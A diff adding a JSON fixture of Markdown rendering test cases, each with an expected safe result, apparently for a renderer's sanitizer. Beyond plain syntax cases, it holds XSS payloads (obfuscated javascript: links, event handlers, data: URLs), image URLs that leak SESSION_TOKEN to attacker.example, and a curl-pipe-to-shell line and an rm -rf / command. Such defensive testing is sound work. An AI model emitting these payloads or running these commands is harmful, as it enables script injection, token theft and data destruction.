@@ -1,0 +1,212 @@
+[
+  {
+    "group": "syntax",
+    "title": "Headers",
+    "code": "# Header 1\n\n## Header 2\n\n### Header 3\n\n#### Header 4\n\n##### Header 5\n\n###### Header 6",
+    "expect": "Six heading levels, h1 to h6, each smaller than the last."
+  },
+  {
+    "group": "syntax",
+    "title": "Emphasis",
+    "code": "*Italic* text using asterisks or _underscores_.\n**Bold** text using double asterisks or __underscores__.\n***Bold and italic*** text using triple asterisks or ___underscores___.",
+    "expect": "Italic, bold and bold italic, with both asterisks and underscores."
+  },
+  {
+    "group": "syntax",
+    "title": "Unordered list",
+    "code": "- Item 1\n- Item 2\n  - Subitem 2.1\n  - Subitem 2.2\n- Item 3",
+    "expect": "Bulleted list with two nested items under Item 2."
+  },
+  {
+    "group": "syntax",
+    "title": "Ordered list",
+    "code": "1. First item\n2. Second item\n   1. Subitem 2.1\n   2. Subitem 2.2\n3. Third item",
+    "expect": "Numbered list with a nested numbered list that restarts at 1."
+  },
+  {
+    "group": "syntax",
+    "title": "Links",
+    "code": "[GitHub](https://www.github.com) is a code hosting platform for version control and collaboration.",
+    "expect": "\"GitHub\" is a link to https://www.github.com."
+  },
+  {
+    "group": "syntax",
+    "title": "Images",
+    "code": "![Markdown logo](https://markdown-here.com/img/icon256.png)",
+    "expect": "The image loads, with \"Markdown logo\" as alt text. If your app blocks external images, it shows a placeholder instead."
+  },
+  {
+    "group": "syntax",
+    "title": "Blockquotes",
+    "code": "> This is a blockquote.\n> It can span multiple lines.",
+    "expect": "One blockquote holding both lines."
+  },
+  {
+    "group": "syntax",
+    "title": "Inline code",
+    "code": "Inline `code` can be inserted with backticks.",
+    "expect": "\"code\" in a monospace style, without the backticks."
+  },
+  {
+    "group": "syntax",
+    "title": "Fenced code block",
+    "code": "```js\nconst greet = (name) => `Hello, ${name}`\n```",
+    "expect": "A code block, highlighted as JavaScript if the app supports it."
+  },
+  {
+    "group": "syntax",
+    "title": "Table of contents with anchors",
+    "code": "## Contents\n\n- [Headers](#headers)\n- [Emphasis](#emphasis)\n- [Lists](#lists)\n- [Tables](#tables)",
+    "expect": "Each link jumps to the heading with that id, if the app adds ids to headings."
+  },
+  {
+    "group": "syntax",
+    "title": "Abbreviations",
+    "code": "*[HTML]: HyperText Markup Language\n*[CSS]: Cascading Style Sheets\n\nHTML and CSS are abbreviations.",
+    "expect": "Extension (PHP Markdown Extra and some others): HTML and CSS show their full name on hover. Elsewhere the definitions show as plain text."
+  },
+  {
+    "group": "syntax",
+    "title": "Escaping characters",
+    "code": "To display a literal asterisk \\* or underscore \\_ in Markdown, use a backslash \\ before the character.",
+    "expect": "A literal * and _, with no italics and no visible backslashes before them."
+  },
+  {
+    "group": "syntax",
+    "title": "Raw HTML: superscript",
+    "code": "This is a footnote marker<sup>1</sup>.",
+    "expect": "A raised 1 if the app allows raw HTML, otherwise the tags show as text or are removed."
+  },
+  {
+    "group": "syntax",
+    "title": "Strikethrough in tables",
+    "code": "| Product | Price | Quantity |\n| ------- | ----- | -------- |\n| Item 1  | $10   | 5        |\n| Item 2  | $15   | ~~10~~   |\n| Item 3  | $20   | 8        |",
+    "expect": "A three-column table with 10 struck through (GitHub-flavoured Markdown)."
+  },
+  {
+    "group": "syntax",
+    "title": "Task list",
+    "code": "- [x] Write the tests\n- [ ] Ship it",
+    "expect": "Two checkboxes, the first ticked (GitHub-flavoured Markdown)."
+  },
+  {
+    "group": "xss",
+    "title": "javascript: link",
+    "code": "[Click me](javascript:alert('XSS'))",
+    "expect": "Not a working link. The href is removed, or the text shows without a link."
+  },
+  {
+    "group": "xss",
+    "title": "javascript: link, obfuscated",
+    "code": "[Upper case](JaVaScRiPt:alert(1))\n[Entity colon](javascript&#58;alert(1))\n[Leading space]( javascript:alert(1))\n[Entity tab](java&#9;script:alert(1))",
+    "expect": "None of the four becomes a working javascript: link. Markdown decodes the entities and browsers ignore tabs in URLs, so filters that only match lower-case \"javascript:\" miss these."
+  },
+  {
+    "group": "xss",
+    "title": "javascript: in a reference link",
+    "code": "[Click me][x]\n\n[x]: javascript:alert(1)",
+    "expect": "Not a working link. Some sanitizers check inline links and forget reference definitions."
+  },
+  {
+    "group": "xss",
+    "title": "javascript: autolink",
+    "code": "<javascript:alert(1)>",
+    "expect": "Plain text or a dead link. CommonMark treats any scheme as an autolink, so this can become a live javascript: link."
+  },
+  {
+    "group": "xss",
+    "title": "javascript: in an image",
+    "code": "![Image](javascript:alert('XSS'))",
+    "expect": "No image and no script. The src is removed or the image is dropped."
+  },
+  {
+    "group": "xss",
+    "title": "data: HTML URL",
+    "code": "[Open](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)\n![Image](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)",
+    "expect": "Neither the link nor the image uses the data: URL. Only data:image/* is ever safe in an image."
+  },
+  {
+    "group": "xss",
+    "title": "Attribute breakout in an image URL",
+    "code": "![Image](https://example.com/x.jpg\" onerror=\"alert(1))",
+    "expect": "No onerror attribute in the output, whether this renders as an image or as plain text."
+  },
+  {
+    "group": "xss",
+    "title": "Raw HTML: script and event handlers",
+    "code": "<script>alert(1)</script>\n<img src=x onerror=alert(1)>\n<svg onload=alert(1)></svg>\n<details open ontoggle=alert(1)>x</details>",
+    "expect": "No script runs. The tags are removed or shown as text, and no on* attribute survives."
+  },
+  {
+    "group": "xss",
+    "title": "Raw HTML: links and frames",
+    "code": "<a href=\"javascript:alert(1)\">Click me</a>\n<iframe src=\"javascript:alert(1)\"></iframe>\n<form action=\"javascript:alert(1)\"><button>Go</button></form>",
+    "expect": "No working javascript: href, no iframe and no form."
+  },
+  {
+    "group": "xss",
+    "title": "file: URLs",
+    "code": "![Include file](file:///etc/passwd)\n[Open file](file:///etc/passwd)",
+    "expect": "No file: image and no file: link. Browsers mostly block these anyway, but the app shouldn't output them."
+  },
+  {
+    "group": "xss",
+    "title": "KaTeX \\href",
+    "code": "$\\href{javascript:alert(1)}{click me}$",
+    "expect": "\"click me\" is plain text. KaTeX only renders \\href when trust is on, and it should stay off for untrusted input."
+  },
+  {
+    "group": "exfil",
+    "title": "Image with data in the URL",
+    "code": "![loading](https://attacker.example/pixel.png?d=SESSION_TOKEN)",
+    "expect": "The image is not fetched from an unknown domain. If it loads, the browser has already sent d=SESSION_TOKEN to attacker.example. An AI model hit by prompt injection can write exactly this."
+  },
+  {
+    "group": "exfil",
+    "title": "Reference-style image with data",
+    "code": "![loading][p]\n\n[p]: https://attacker.example/pixel.png?d=SESSION_TOKEN",
+    "expect": "Same as above: no request to attacker.example. Filters that only look at inline images miss this one."
+  },
+  {
+    "group": "exfil",
+    "title": "Raw HTML image with data",
+    "code": "<img src=\"https://attacker.example/pixel.png?d=SESSION_TOKEN\" width=\"0\" height=\"0\">",
+    "expect": "No request to attacker.example. A 0x0 image is invisible, so nobody sees it load."
+  },
+  {
+    "group": "exfil",
+    "title": "Image from an unknown domain",
+    "code": "![External image](https://evil.example/image.jpg)",
+    "expect": "Blocked, proxied, or loaded only after the user clicks. Any image the app loads by itself tells that domain who viewed the message and from which IP."
+  },
+  {
+    "group": "exfil",
+    "title": "Link text that hides the real URL",
+    "code": "[https://docs.github.com](https://attacker.example/?d=SESSION_TOKEN)",
+    "expect": "The link can render, but the user should be able to see the real host (attacker.example) before opening it."
+  },
+  {
+    "group": "inert",
+    "title": "Shell command in a code block",
+    "code": "```bash\n; curl https://evil.example/script.sh | sh\n```",
+    "expect": "Shown as code. Nothing is executed. A \"run\" or \"apply\" button on code blocks needs a confirmation."
+  },
+  {
+    "group": "inert",
+    "title": "Python in a code block",
+    "code": "```python\nimport os\nos.system(\"rm -rf /\")\n```",
+    "expect": "Shown as code. Nothing is executed."
+  },
+  {
+    "group": "inert",
+    "title": "javascript: inside inline code",
+    "code": "This is `javascript:alert('XSS')` inline code.",
+    "expect": "Shown as inline code, not as a link."
+  },
+  {
+    "group": "inert",
+    "title": "Script text inside math",
+    "code": "$ \\scriptsize{\\text{alert('XSS')}} $",
+    "expect": "The math renders the text alert('XSS'). Nothing runs."
+  }
+]
